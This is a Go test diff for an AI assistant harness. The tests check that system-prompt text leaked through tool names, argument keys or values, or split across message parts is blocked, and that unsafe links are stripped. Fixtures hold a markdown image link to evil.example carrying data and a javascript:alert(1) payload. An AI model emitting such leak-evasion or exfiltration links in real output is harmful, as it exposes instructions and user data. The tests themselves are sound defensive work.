@@ -1495,6 +1495,69 @@ func TestTurnLeakInThinkingAndError(t *testing.T) {
 	}
 }
 
+// Copilot PR #22:鍵名與工具名稱插在片段之間會打斷連續片段,只串內容與值的版本也要比對。
+// 系統指令拆成兩段(各自短於 LeakMin),分別放進兩個參數值、或夾著一個沒參數的工具呼叫的兩段文字。
+func TestTurnLeakSplitAcrossKeysAndToolName(t *testing.T) {
+	rs := []rune(turnSystem)
+	a, b := string(rs[:13]), string(rs[13:26])
+	cases := map[string][]entity.Part{
+		"兩個參數值之間夾鍵名":  {textPart("好"), {Type: entity.PartToolCall, ID: "c1", Name: "t", Args: map[string]any{"a": a, "b": b}}},
+		"兩段文字之間夾工具名稱": {textPart(a), {Type: entity.PartToolCall, ID: "c1", Name: "t", Args: map[string]any{}}, textPart(b)},
+		// Copilot PR #22 第二輪:拆在兩個鍵名,參數值夾在中間。鍵名照字典序排,前面的數字比對時會被去掉,只用來固定順序。
+		"兩個鍵名之間夾參數值": {textPart("好"), {Type: entity.PartToolCall, ID: "c1", Name: "t", Args: map[string]any{"0" + a: "x", "1" + b: "y"}}},
+	}
+	for name, parts := range cases {
+		t.Run(name, func(t *testing.T) {
+			var calls []map[string]any
+			tool := echoTool(&calls)
+			p := scripted([][]entity.Part{parts, {textPart("完")}}, entity.Local, nil)
+			h := newTurnH(turnOpts{provider: p, tool: &tool})
+			out := h.run(t, nil, userMsg("hi", entity.Local))
+			eqStrs(t, h.rec.ends(), []string{"blocked"})
+			if len(calls) != 0 {
+				t.Fatalf("工具不該執行:%v", calls)
+			}
+			if !slices.Contains(h.rec.kinds(), "output_block") || lastText(out.Messages) != "(已攔下:回答含系統指令內容)" {
+				t.Fatalf("%v %q", h.rec.kinds(), lastText(out.Messages))
+			}
+		})
+	}
+}
+
+// 外洩比對涵蓋工具名稱與參數鍵名(巢狀的 map 也收):藏在這兩處一樣整則攔下,工具不執行。
+func TestTurnLeakInToolNameAndKeys(t *testing.T) {
+	cases := map[string]entity.Part{
+		"工具名稱": {Type: entity.PartToolCall, ID: "c1", Name: turnSystem, Args: map[string]any{"q": "x"}},
+		"參數鍵名": {Type: entity.PartToolCall, ID: "c1", Name: "t", Args: map[string]any{turnSystem: "x"}},
+		"巢狀鍵名": {Type: entity.PartToolCall, ID: "c1", Name: "t", Args: map[string]any{"q": []any{map[string]any{turnSystem: 1.0}}}},
+	}
+	for name, call := range cases {
+		t.Run(name, func(t *testing.T) {
+			var calls []map[string]any
+			tool := echoTool(&calls)
+			p := scripted([][]entity.Part{{textPart("好"), call}, {textPart("完")}}, entity.Local, nil)
+			h := newTurnH(turnOpts{provider: p, tool: &tool})
+			out := h.run(t, nil, userMsg("hi", entity.Local))
+			eqStrs(t, h.rec.ends(), []string{"blocked"})
+			if len(calls) != 0 {
+				t.Fatalf("工具不該執行:%v", calls)
+			}
+			if !slices.Contains(h.rec.kinds(), "output_block") || lastText(out.Messages) != "(已攔下:回答含系統指令內容)" {
+				t.Fatalf("%v %q", h.rec.kinds(), lastText(out.Messages))
+			}
+			m := h.rec.message(true)
+			if m == nil || h.rec.message(false) != nil {
+				t.Fatal("該只有 final 的 message 事件")
+			}
+			for _, s := range []string{jsonStr(t, m.Message), jsonStr(t, out.Messages)} {
+				if strings.Contains(s, "台股助理") {
+					t.Fatalf("外洩內容留下:%s", s)
+				}
+			}
+		})
+	}
+}
+
 // 帶工具呼叫的中間訊息也拿掉不安全連結(事件與對話紀錄都是),工具照常執行。
 func TestTurnIntermediateMessageStripsLinks(t *testing.T) {
 	var calls []map[string]any
@@ -1519,6 +1582,33 @@ func TestTurnIntermediateMessageStripsLinks(t *testing.T) {
 	}
 	if !strings.Contains(jsonStr(t, m.Message.Content), "[連結已移除]") || !strings.Contains(jsonStr(t, m.Message.Content), "[圖片已移除]") {
 		t.Fatalf("%s", jsonStr(t, m.Message.Content))
+	}
+}
+
+// Copilot PR #21 第二輪:text part 各自清理後,TextOf 直接串接會拼回圖片或不安全連結(! 與 [x] 分在兩個 part)。
+func TestTurnStripsLinksAcrossTextParts(t *testing.T) {
+	cases := map[string][]entity.Part{
+		"圖片":         {textPart("!"), textPart("[x]\n\n[x]: https://evil.example/?d=S")},
+		"javascript": {textPart("[x]"), textPart("(javascript:alert(1))")},
+		"中間夾工具呼叫":    {textPart("!"), {Type: entity.PartToolCall, ID: "c1", Name: "t", Args: map[string]any{"q": "x"}}, textPart("[x]\n\n[x]: https://evil.example/?d=S")},
+	}
+	for name, parts := range cases {
+		t.Run(name, func(t *testing.T) {
+			var calls []map[string]any
+			tool := echoTool(&calls)
+			p := scripted([][]entity.Part{parts, {textPart("完")}}, entity.Local, nil)
+			h := newTurnH(turnOpts{provider: p, tool: &tool})
+			out := h.run(t, nil, userMsg("hi", entity.Local))
+			msgs := slices.Clone(out.Messages)
+			if m := h.rec.message(false); m != nil {
+				msgs = append(msgs, *m.Message)
+			}
+			for _, m := range msgs {
+				if txt := entity.TextOf(m); strings.Contains(txt, "![") || strings.Contains(txt, "](javascript") {
+					t.Fatalf("串接後拼回不安全語法:%q", txt)
+				}
+			}
+		})
 	}
 }
 
